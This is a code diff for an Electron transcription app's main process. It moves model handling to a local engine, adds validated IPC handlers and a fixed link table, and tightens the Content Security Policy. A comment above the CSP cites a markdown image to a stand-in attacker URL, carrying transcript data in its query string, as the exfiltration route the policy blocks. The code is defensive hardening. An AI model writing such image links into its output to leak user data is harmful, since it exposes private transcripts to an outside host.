@@ -22,46 +22,37 @@ import type { ExportedAudio, SelectedFile } from './preload';
 import { parseCli, renderOutput, USAGE, type CliJob } from './cli';
 import { cancelFfmpeg, discardExport, discardStaleExports, exportAudio, extractAudio, ffmpegBinary, isExport } from './audio';
 import { pickUiLang, setUiLang, t, UI_LANGS, type UiLang } from './i18n';
-import { API_CHUNK_S, MAX_BROWSER_DECODE, SAMPLE_RATE } from './pcm';
+import { API_CHUNK_S, LOCAL_CHUNK_S, MAX_BROWSER_DECODE, SAMPLE_RATE } from './pcm';
 import { MAX_PROMPT, type AiTask } from './prompts';
 import { AI_TASKS, cancelAi, runApi } from './summary';
 import { aiSettings, saveAiSettings } from './aiSettings';
 import { API_ROLES, parseUpdate, type AiSettings, type ApiRole } from './api';
 import { transcribeApi } from './speech';
+import {
+  cancelPrepare,
+  deleteLocal,
+  localGpu,
+  localStates,
+  prepareLocal,
+  runLocal,
+  stopLocal,
+  unloadLocal,
+} from './local';
+import { MODEL_IDS, type ModelId } from './models';
+import { LINKS, type LinkId } from './links';
 import { loginShellPath } from './executables';
 import { handleSquirrel } from './squirrel';
 
-// Linux hides WebGPU behind a flag and needs the Vulkan backend explicitly; without both, requestAdapter()
-// returns null (or only SwiftShader) and transcription drops to the much slower wasm engine.
-// Vulkan also switches window compositing, which paints an empty window on this stack — so composite on the
-// CPU instead. Our UI is text and a progress bar; the GPU is here for the model, not for the chrome.
-if (process.platform === 'linux') {
-  app.commandLine.appendSwitch('enable-unsafe-webgpu');
-  app.commandLine.appendSwitch('enable-features', 'Vulkan');
-  app.commandLine.appendSwitch('disable-gpu-compositing');
-}
-
-// Chromium caps every GPU disk cache at 6 MB. Dawn stores one VkPipelineCache blob per pipeline in
-// DawnWebGPUCache and Whisper builds hundreds of them at ~20 KB each, so the cache kept evicting itself and
-// every cold start recompiled all shaders: minutes at 0 % with the GPU process on five cores. 512 MB holds the set.
-app.commandLine.appendSwitch('gpu-disk-cache-size-kb', String(512 * 1024));
-// The weights live in Cache Storage, and Chromium's network cache was quietly keeping a second copy of the same
-// download — 426 MB of it, measured next to the 727 MB that is the model itself. Nothing here needs a big HTTP
-// cache: the model is fetched once and read from Cache Storage ever after.
-app.commandLine.appendSwitch('disk-cache-size', String(64 * 1024 * 1024));
-
-// Chromium refuses CacheStorage on file://, and @huggingface/transformers treats that as "no cache available"
-// and re-downloads the model — the packaged app pulled the whole Whisper checkpoint from HuggingFace on every
-// launch, while the dev server (http://localhost) cached it fine. A standard+secure scheme gives the renderer a
-// real origin, which is what the Cache API keys on. Must be called before `ready`.
+// The window is served on a standard, secure scheme of its own rather than file://, so it has a real origin:
+// localStorage (theme, language, model, prompts) is keyed by it, and a dev run shares it with the installed app
+// (see serveDev). Must be called before `ready`.
 const APP_SCHEME = 'app';
 const APP_ORIGIN = `${APP_SCHEME}://bundle`;
 
 protocol.registerSchemesAsPrivileged([
   {
     scheme: APP_SCHEME,
-    // secure: CacheStorage needs a secure context. supportFetchAPI: the module worker and the onnxruntime .wasm
-    // are fetched from this origin. corsEnabled: the worker fetches model files from huggingface.co.
+    // secure: a secure context, as on https. supportFetchAPI and corsEnabled: the dev server's module scripts.
     privileges: { standard: true, secure: true, supportFetchAPI: true, corsEnabled: true },
   },
 ]);
@@ -71,8 +62,6 @@ const squirrel = handleSquirrel();
 
 // Before anything looks a program up: from Finder or the Dock a macOS app gets launchd's bare PATH.
 if (process.platform === 'darwin') process.env.PATH = loginShellPath() ?? process.env.PATH;
-
-const GPU_LOG_CAP = 64 * 1024; // past this the GPU crash log starts over
 
 const MIN_WIDTH = 640;
 const MIN_HEIGHT = 520;
@@ -183,7 +172,7 @@ const openBundle = (options: BrowserWindowConstructorOptions, hash = ''): Browse
   const window = new BrowserWindow({
     ...options,
     webPreferences: {
-      preload: path.join(__dirname, 'preload.js'),
+      preload: path.join(__dirname, 'preload.cjs'),
       contextIsolation: true,
       nodeIntegration: false,
       sandbox: true, // the default, spelled out: the preload below relies on it
@@ -243,12 +232,13 @@ const exitWith = (code: number, stream: NodeJS.WriteStream, text: string): void 
   stream.write(text, () => app.exit(code));
 };
 
-// Set while a command-line run is in flight; the GPU crash handler below fails it through this.
+// Set while a command-line run is in flight; a second launch is turned away through it.
 let cliFail: ((message: string) => void) | null = null;
 
 /**
  * Runs one `--transcribe` job in a hidden window (see headless.ts) and exits: 0 with the result on stdout, or 1
- * with the reason on stderr. The model needs the window's Chromium — WebGPU and the Cache Storage it lives in.
+ * with the reason on stderr. The window is where the settings are (localStorage) and where the piece loop runs,
+ * the same one a click starts.
  */
 const runCli = (job: CliJob): void => {
   let window: BrowserWindow | null = null;
@@ -291,19 +281,17 @@ const runCli = (job: CliJob): void => {
 const rendererRoot = (): string => path.join(__dirname, `../renderer/${MAIN_WINDOW_VITE_NAME}`);
 
 /** Serves the built renderer over app://. Anything resolving outside the bundle directory is refused. */
-// What the window actually needs: the bundle itself, wasm compilation for onnxruntime, its blob workers, the
-// weights from Hugging Face (which redirects to cdn-lfs* / transfer.xethub.hf.co), and the bundled font. The
+// What the window actually needs: the bundle itself and the bundled font; models are downloaded by main. The
 // point of it is the one real hole — a `![](https://attacker/x?d=…)` in what the model writes back would
 // otherwise exfiltrate a slice of the transcript. It goes here and not in a meta tag because index.html is
 // also served by the dev server, where react-refresh's inline script would force 'unsafe-inline'.
 const CSP = [
   "default-src 'none'",
-  "script-src 'self' 'wasm-unsafe-eval'",
-  "worker-src 'self' blob:",
+  "script-src 'self'",
   "style-src 'self' 'unsafe-inline'",
   "img-src 'self' data:",
   "font-src 'self' data:",
-  "connect-src 'self' https://huggingface.co https://*.hf.co https://*.huggingface.co",
+  "connect-src 'self'",
   "form-action 'none'",
   "base-uri 'none'",
 ].join('; ');
@@ -316,8 +304,8 @@ const serveBundle = async (request: Request): Promise<Response> => {
   // path.join normalises the "..", so this catches both plain and percent-encoded traversal.
   if (file !== root && !file.startsWith(root + path.sep)) return new Response(null, { status: 403 });
 
-  // A missing file rejects instead of answering 404. The offline worker asks for /models/… on purpose (see
-  // worker.ts), and a rejection here would land in stderr as a bare `net::ERR_FILE_NOT_FOUND`.
+  // A missing file rejects instead of answering 404; a rejection here would land in stderr as a bare
+  // `net::ERR_FILE_NOT_FOUND`.
   const response = await net.fetch(pathToFileURL(file).toString()).catch(() => null);
   if (response === null) return new Response(null, { status: 404 });
   const headers = new Headers(response.headers);
@@ -326,9 +314,9 @@ const serveBundle = async (request: Request): Promise<Response> => {
 };
 
 /**
- * A dev run answers app:// from the Vite dev server instead of the bundle. Chromium keys Cache Storage and
- * localStorage by origin, so on its own localhost origin a dev window saw neither the downloaded model nor the
- * person's settings; on app://bundle it shares both with the installed app. HMR still works: Vite's client
+ * A dev run answers app:// from the Vite dev server instead of the bundle. Chromium keys localStorage by origin,
+ * so on its own localhost origin a dev window did not see the person's settings; on app://bundle it shares them
+ * with the installed app. HMR still works: Vite's client
  * cannot reach a socket on app:// and falls back to the dev server's own address.
  */
 const serveDev =
@@ -374,17 +362,45 @@ ipcMain.handle('audio:export', (event, filePath: unknown): Promise<ExportedAudio
   exportAudio(requirePath(filePath, 'audio:export'), (percent) => event.sender.send('audio:progress', percent)),
 );
 
+const requireLanguage = (value: unknown, channel: string): string | null => {
+  if (value !== null && (typeof value !== 'string' || !/^[a-z]{2}$/.test(value))) {
+    throw new Error(`${channel}: malformed language`);
+  }
+  return value;
+};
+
 // One piece of the recording to the transcription API. The window cuts it; main checks the cut is one it agreed
 // to (a stop goes through ai:cancel, like a summary's).
 ipcMain.handle('speech:run', (_event, samples: unknown, language: unknown) => {
   if (!(samples instanceof Float32Array) || samples.length === 0 || samples.length > API_CHUNK_S * SAMPLE_RATE) {
     throw new Error('speech:run needs at most one chunk of samples');
   }
-  if (language !== null && (typeof language !== 'string' || !/^[a-z]{2}$/.test(language))) {
-    throw new Error('speech:run: malformed language');
-  }
-  return transcribeApi(samples, language);
+  return transcribeApi(samples, requireLanguage(language, 'speech:run'));
 });
+
+const requireModel = (value: unknown, channel: string): ModelId => {
+  if (!MODEL_IDS.includes(value as ModelId)) throw new Error(`${channel}: unknown model`);
+  return value as ModelId;
+};
+
+// The local engine (local.ts). Its download reports to the window that asked for it.
+ipcMain.handle('local:info', async () => ({ states: await localStates(), gpu: await localGpu() }));
+ipcMain.handle('local:prepare', (event, id: unknown): Promise<string> =>
+  prepareLocal(requireModel(id, 'local:prepare'), (percent) => event.sender.send('local:progress', percent)),
+);
+ipcMain.on('local:unload', () => {
+  cancelPrepare();
+  unloadLocal();
+});
+ipcMain.handle('local:delete', (_event, id: unknown): Promise<void> => deleteLocal(requireModel(id, 'local:delete')));
+// One piece, as the window cut it; a stop goes through local:stop.
+ipcMain.handle('local:run', (_event, samples: unknown, language: unknown) => {
+  if (!(samples instanceof Float32Array) || samples.length === 0 || samples.length > LOCAL_CHUNK_S * SAMPLE_RATE) {
+    throw new Error('local:run needs at most one piece of samples');
+  }
+  return runLocal(samples, requireLanguage(language, 'local:run'));
+});
+ipcMain.on('local:stop', stopLocal);
 
 // Without ffmpeg the window decodes the file itself, with the browser's decoder, and for that it needs the
 // bytes. Only as far as that decoder can reasonably go: it holds the whole thing in memory at once.
@@ -536,9 +552,10 @@ ipcMain.on('ai:cancel', cancelAi);
 // The engine behind ai:run. The window gets the settings without the key, and a failed save comes back as words
 // to show next to the form rather than as a rejection Electron would wrap in its own «Error invoking…» prefix.
 ipcMain.handle('ai:settings', (): AiSettings => aiSettings());
-ipcMain.handle('ai:settings:set', (_event, update: unknown): { settings: AiSettings } | { error: string } => {
+type SaveAnswer = { settings: AiSettings } | { error: string };
+ipcMain.handle('ai:settings:set', async (_event, update: unknown): Promise<SaveAnswer> => {
   try {
-    return { settings: saveAiSettings(parseUpdate(update)) };
+    return { settings: await saveAiSettings(parseUpdate(update)) };
   } catch (error) {
     return { error: error instanceof Error ? error.message : String(error) };
   }
@@ -655,35 +672,21 @@ app.on('second-instance', (_event, _argv, _cwd, data) => {
 // Whether the machine has an ffmpeg at all; the window asks once and offers the download page if it has not.
 ipcMain.handle('ffmpeg:present', (): boolean => ffmpegBinary() !== null);
 
-// The one external link the app opens, and it is a constant: nothing from the renderer reaches shell.
-ipcMain.on('ffmpeg:download', () => void shell.openExternal('https://ffmpeg.org/download.html'));
+// The pages the app opens are constants (links.ts): the window names one, and no address it sends reaches shell.
+ipcMain.on('link:open', (_event, id: unknown) => {
+  if (typeof id === 'string' && Object.hasOwn(LINKS, id)) void shell.openExternal(LINKS[id as LinkId]);
+});
 
 const cleanup = (): void => {
   cancelFfmpeg(); // a conversion still running would outlive the window
   cancelAi(); // and so would a claude run
+  cancelPrepare(); // and a model download
+  stopLocal();
   discardExport();
   releaseInhibitor(); // the pipe would do it anyway; this is the tidy way out
 };
 
 app.on('will-quit', cleanup);
-
-// A dead GPU process takes the WebGPU device and the model with it; the renderer would otherwise wait forever at 0 %.
-app.on('child-process-gone', (_event, details) => {
-  if (details.type !== 'GPU') return;
-  const line = `${new Date().toISOString()} GPU process gone: ${details.reason}, exit code ${details.exitCode}`;
-  console.error(line);
-  const log = path.join(app.getPath('userData'), 'gpu.log');
-  try {
-    // Start over instead of rotating: the last crashes are the ones worth reading, and userData in this app
-    // already has a history of growing on its own.
-    if (fs.statSync(log).size > GPU_LOG_CAP) fs.rmSync(log);
-  } catch {
-    // no log yet, or it cannot be read — either way the append below is still worth trying
-  }
-  fs.appendFile(log, `${line}\n`, () => {});
-  mainWindow?.webContents.send('gpu:gone', t().error.gpuGone(details.reason, details.exitCode));
-  cliFail?.(t().error.gpuGone(details.reason, details.exitCode));
-});
 
 // Quit when all windows are closed, except on macOS. There, it's common
 // for applications and their menu bar to stay active until the user quits
